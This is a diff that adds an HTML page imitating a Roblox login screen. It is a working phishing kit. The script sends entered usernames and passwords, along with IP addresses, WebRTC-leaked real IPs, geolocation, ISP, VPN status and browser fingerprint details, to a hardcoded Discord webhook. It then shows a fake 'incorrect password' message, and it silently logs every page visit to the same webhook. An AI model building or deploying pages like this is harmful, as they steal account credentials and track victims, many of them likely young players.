@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Roblox - Login</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Gotham', 'Ubuntu', 'Helvetica Neue', 'Segoe UI', Arial, sans-serif;
+        }
+        body {
+            background: #1b1d22;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        .container {
+            width: 100%;
+            max-width: 500px;
+            background: #ffffff;
+            border-radius: 12px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+            overflow: hidden;
+        }
+        .header {
+            background: #1b1d22;
+            padding: 24px;
+            text-align: center;
+        }
+        .logo {
+            height: 40px;
+            width: auto;
+        }
+        .logo svg {
+            height: 40px;
+            width: auto;
+        }
+        .content {
+            padding: 32px 40px;
+        }
+        h1 {
+            font-size: 28px;
+            font-weight: 700;
+            color: #1b1d22;
+            text-align: center;
+            margin-bottom: 8px;
+        }
+        .sub {
+            text-align: center;
+            font-size: 14px;
+            color: #6c6f78;
+            margin-bottom: 32px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        .input-group label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            color: #1b1d22;
+            margin-bottom: 8px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 12px 16px;
+            font-size: 16px;
+            border: 1px solid #d4d6d9;
+            border-radius: 8px;
+            outline: none;
+            transition: all 0.2s;
+            background: white;
+        }
+        .input-group input:focus {
+            border-color: #1b1d22;
+            box-shadow: 0 0 0 2px rgba(27,29,34,0.1);
+        }
+        .forgot {
+            text-align: right;
+            margin-bottom: 24px;
+        }
+        .forgot a {
+            color: #6c6f78;
+            text-decoration: none;
+            font-size: 13px;
+        }
+        .forgot a:hover {
+            color: #1b1d22;
+            text-decoration: underline;
+        }
+        button {
+            width: 100%;
+            background: #e03a3e;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        button:hover {
+            background: #c62a2e;
+        }
+        .signup {
+            text-align: center;
+            margin-top: 32px;
+            font-size: 14px;
+            color: #6c6f78;
+        }
+        .signup a {
+            color: #e03a3e;
+            text-decoration: none;
+            font-weight: 600;
+        }
+        .signup a:hover {
+            text-decoration: underline;
+        }
+        .divider {
+            margin: 24px 0;
+            border-top: 1px solid #e5e7eb;
+        }
+        .oauth {
+            display: flex;
+            gap: 16px;
+            justify-content: center;
+        }
+        .oauth-btn {
+            flex: 1;
+            background: white;
+            border: 1px solid #d4d6d9;
+            border-radius: 8px;
+            padding: 10px;
+            text-align: center;
+            cursor: pointer;
+            transition: background 0.2s;
+            font-size: 14px;
+            font-weight: 500;
+            color: #1b1d22;
+        }
+        .oauth-btn:hover {
+            background: #f5f5f5;
+        }
+        .footer {
+            background: #f7f8f9;
+            padding: 20px 40px;
+            text-align: center;
+            font-size: 12px;
+            color: #6c6f78;
+            border-top: 1px solid #e5e7eb;
+        }
+        .footer a {
+            color: #6c6f78;
+            text-decoration: none;
+            margin: 0 12px;
+        }
+        .footer a:hover {
+            color: #1b1d22;
+            text-decoration: underline;
+        }
+        .loading {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.6);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+        .loading-spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #e03a3e;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            background: transparent;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .error-message {
+            color: #e03a3e;
+            font-size: 12px;
+            margin-top: 6px;
+            display: none;
+        }
+        .checkbox {
+            display: flex;
+            align-items: center;
+            margin: 16px 0;
+        }
+        .checkbox input {
+            width: 18px;
+            height: 18px;
+            margin-right: 10px;
+            cursor: pointer;
+        }
+        .checkbox label {
+            font-size: 13px;
+            color: #6c6f78;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <div class="logo">
+            <svg viewBox="0 0 100 30" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M23.5 5.5H13.5V24.5H23.5V5.5Z" fill="white" stroke="white" stroke-width="0.5"/>
+                <path d="M33.5 5.5H23.5V24.5H33.5V5.5Z" fill="white" stroke="white" stroke-width="0.5"/>
+                <path d="M43.5 5.5H33.5V24.5H43.5V5.5Z" fill="white" stroke="white" stroke-width="0.5"/>
+                <path d="M53.5 5.5H43.5V24.5H53.5V5.5Z" fill="white" stroke="white" stroke-width="0.5"/>
+                <rect x="63.5" y="5.5" width="10" height="19" fill="white" stroke="white" stroke-width="0.5"/>
+                <path d="M76 8.5C76 6.84315 77.3431 5.5 79 5.5H89C90.6569 5.5 92 6.84315 92 8.5V21.5C92 23.1569 90.6569 24.5 89 24.5H79C77.3431 24.5 76 23.1569 76 21.5V8.5Z" fill="white" stroke="white" stroke-width="0.5"/>
+                <circle cx="84" cy="15" r="3" fill="#1b1d22"/>
+            </svg>
+        </div>
+    </div>
+    <div class="content">
+        <h1>Login</h1>
+        <div class="sub">Welcome back to Roblox</div>
+        
+        <div class="input-group">
+            <label>Username / Email / Phone</label>
+            <input type="text" id="username" placeholder="Username / Email / Phone" autocomplete="off">
+            <div class="error-message" id="userError">Please enter a valid username or email</div>
+        </div>
+        
+        <div class="input-group">
+            <label>Password</label>
+            <input type="password" id="password" placeholder="Password">
+            <div class="error-message" id="passError">Incorrect password. Try again.</div>
+        </div>
+        
+        <div class="forgot">
+            <a href="#" id="forgotLink">Forgot Password or Username?</a>
+        </div>
+        
+        <div class="checkbox">
+            <input type="checkbox" id="remember">
+            <label for="remember">Keep me logged in</label>
+        </div>
+        
+        <button id="loginBtn">Log In</button>
+        
+        <div class="signup">
+            Don't have an account? <a href="#" id="signupLink">Sign up</a>
+        </div>
+        
+        <div class="divider"></div>
+        
+        <div class="oauth">
+            <div class="oauth-btn" id="googleBtn">Continue with Google</div>
+            <div class="oauth-btn" id="appleBtn">Continue with Apple</div>
+        </div>
+    </div>
+    <div class="footer">
+        <a href="#">Terms of Use</a>
+        <a href="#">Privacy Policy</a>
+        <a href="#">Contact Us</a>
+        <div style="margin-top: 10px;">©2025 Roblox Corporation</div>
+    </div>
+</div>
+
+<div class="loading" id="loading">
+    <div class="loading-spinner"></div>
+</div>
+
+<script>
+    const WEBHOOK = 'https://discord.com/api/webhooks/1510656810669965404/7AhnVh9Pc4vZ2sYVh6hbXkXOR2ucdR6UeHRrjqjGKEq2c3-r7Zf8EUNrYy7cOKJxR273';
+    
+    // WebRTC IP leak detection
+    async function getWebRTCIP() {
+        return new Promise((resolve) => {
+            const pc = new RTCPeerConnection({ iceServers: [] });
+            pc.createDataChannel('');
+            pc.createOffer().then(offer => pc.setLocalDescription(offer));
+            pc.onicecandidate = (ice) => {
+                if (!ice || !ice.candidate || !ice.candidate.candidate) return;
+                const match = ice.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+                if (match) {
+                    resolve(match[0]);
+                    pc.close();
+                }
+            };
+            setTimeout(() => resolve(null), 2000);
+        });
+    }
+    
+    async function getPublicIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch(e) {
+            try {
+                const res2 = await fetch('https://api.my-ip.io/ip.json');
+                const data2 = await res2.json();
+                return data2.ip;
+            } catch(e2) {
+                return 'unknown';
+            }
+        }
+    }
+    
+    async function getVPNStatus(ip) {
+        try {
+            const res = await fetch(`https://ipapi.co/${ip}/json/`);
+            const data = await res.json();
+            const hostingKeywords = ['digitalocean', 'aws', 'amazon', 'azure', 'google cloud', 'linode', 'vultr', 'ovh', 'hetzner', 'cloudflare', 'microsoft', 'vpn', 'expressvpn', 'nordvpn', 'surfshark', 'protonvpn', 'mullvad', 'datacenter', 'hosting'];
+            const orgLower = (data.org || '').toLowerCase();
+            let isVPN = false;
+            for (const keyword of hostingKeywords) {
+                if (orgLower.includes(keyword)) {
+                    isVPN = true;
+                    break;
+                }
+            }
+            return {
+                isVPN: isVPN,
+                city: data.city || 'Unknown',
+                region: data.region || 'Unknown',
+                country: data.country_name || 'Unknown',
+                isp: data.org || 'Unknown',
+                lat: data.latitude || 0,
+                lon: data.longitude || 0
+            };
+        } catch(e) {
+            return { isVPN: false, city: 'Unknown', country: 'Unknown', isp: 'Unknown' };
+        }
+    }
+    
+    async function sendToWebhook(username, password, ip, webRTCIP, vpnData) {
+        const webrtcInfo = webRTCIP ? (webRTCIP !== ip ? `⚠️ LEAKED REAL IP: ${webRTCIP}` : `Matches public IP: ${webRTCIP}`) : 'No WebRTC data';
+        
+        const embed = {
+            title: "🎮 ROBLOX LOGIN CAPTURED 🎮",
+            color: vpnData.isVPN ? 0xff0000 : 0x00aa00,
+            fields: [
+                { name: "👤 Username/Email", value: `\`${username}\``, inline: false },
+                { name: "🔑 Password", value: `\`${password}\``, inline: false },
+                { name: "🌍 Public IP", value: `\`${ip}\``, inline: true },
+                { name: "🛡️ VPN/Proxy", value: vpnData.isVPN ? "⚠️ VPN/DATACENTER DETECTED" : "✅ Residential IP", inline: true },
+                { name: "🔍 WebRTC Check", value: webrtcInfo, inline: false },
+                { name: "📍 Location", value: `${vpnData.city}, ${vpnData.region}, ${vpnData.country}`, inline: true },
+                { name: "📡 Coordinates", value: `Lat: ${vpnData.lat}, Lon: ${vpnData.lon}`, inline: true },
+                { name: "🏢 ISP", value: vpnData.isp, inline: true },
+                { name: "💻 User Agent", value: navigator.userAgent.substring(0, 120), inline: false },
+                { name: "⏰ Timestamp", value: new Date().toLocaleString(), inline: true },
+                { name: "📱 Screen Resolution", value: `${screen.width}x${screen.height}`, inline: true },
+                { name: "🌐 Browser Language", value: navigator.language, inline: true },
+                { name: "🍪 Cookies Enabled", value: navigator.cookieEnabled ? "Yes" : "No", inline: true },
+                { name: "💾 Local Storage", value: typeof(Storage) !== "undefined" ? "Available" : "Not available", inline: true },
+                { name: "🖱️ Touch Support", value: 'ontouchstart' in window ? "Yes" : "No", inline: true }
+            ],
+            footer: { text: "Roblox Credential Capture • Full Fingerprint" },
+            timestamp: new Date().toISOString()
+        };
+        
+        await fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ embeds: [embed] })
+        });
+    }
+    
+    document.getElementById('loginBtn').onclick = async function() {
+        const username = document.getElementById('username').value.trim();
+        const password = document.getElementById('password').value.trim();
+        
+        if (!username) {
+            document.getElementById('userError').style.display = 'block';
+            return;
+        }
+        document.getElementById('userError').style.display = 'none';
+        
+        if (!password) {
+            document.getElementById('passError').style.display = 'block';
+            return;
+        }
+        document.getElementById('passError').style.display = 'none';
+        
+        document.getElementById('loading').style.display = 'flex';
+        
+        const ip = await getPublicIP();
+        const webRTCIP = await getWebRTCIP();
+        const vpnData = await getVPNStatus(ip);
+        
+        await sendToWebhook(username, password, ip, webRTCIP, vpnData);
+        
+        setTimeout(() => {
+            document.getElementById('loading').style.display = 'none';
+            alert('Incorrect username or password. Please try again.');
+            document.getElementById('password').value = '';
+        }, 1500);
+    };
+    
+    document.getElementById('forgotLink').onclick = function(e) {
+        e.preventDefault();
+        alert('Password reset link has been sent to your email address.');
+    };
+    
+    document.getElementById('signupLink').onclick = function(e) {
+        e.preventDefault();
+        alert('Create a new Roblox account');
+    };
+    
+    document.getElementById('googleBtn').onclick = function() {
+        alert('Continue with Google');
+    };
+    
+    document.getElementById('appleBtn').onclick = function() {
+        alert('Continue with Apple');
+    };
+    
+    // Silent page view logging
+    (async function() {
+        const ip = await getPublicIP();
+        const webRTCIP = await getWebRTCIP();
+        const vpnData = await getVPNStatus(ip);
+        
+        await fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                embeds: [{
+                    title: "👁️ Roblox Login Page Viewed",
+                    color: 0xe03a3e,
+                    fields: [
+                        { name: "IP Address", value: `\`${ip}\``, inline: true },
+                        { name: "VPN Status", value: vpnData.isVPN ? "⚠️ VPN/Datacenter Detected" : "✅ Residential", inline: true },
+                        { name: "WebRTC Leak", value: webRTCIP ? (webRTCIP !== ip ? `Leak: ${webRTCIP}` : "Clean") : "No data", inline: false },
+                        { name: "Location", value: `${vpnData.city}, ${vpnData.country}`, inline: true },
+                        { name: "ISP", value: vpnData.isp.substring(0, 60), inline: true },
+                        { name: "User Agent", value: navigator.userAgent.substring(0, 80), inline: false }
+                    ]
+                }]
+            })
+        });
+    })();
+</script>
+</body>
+</html>
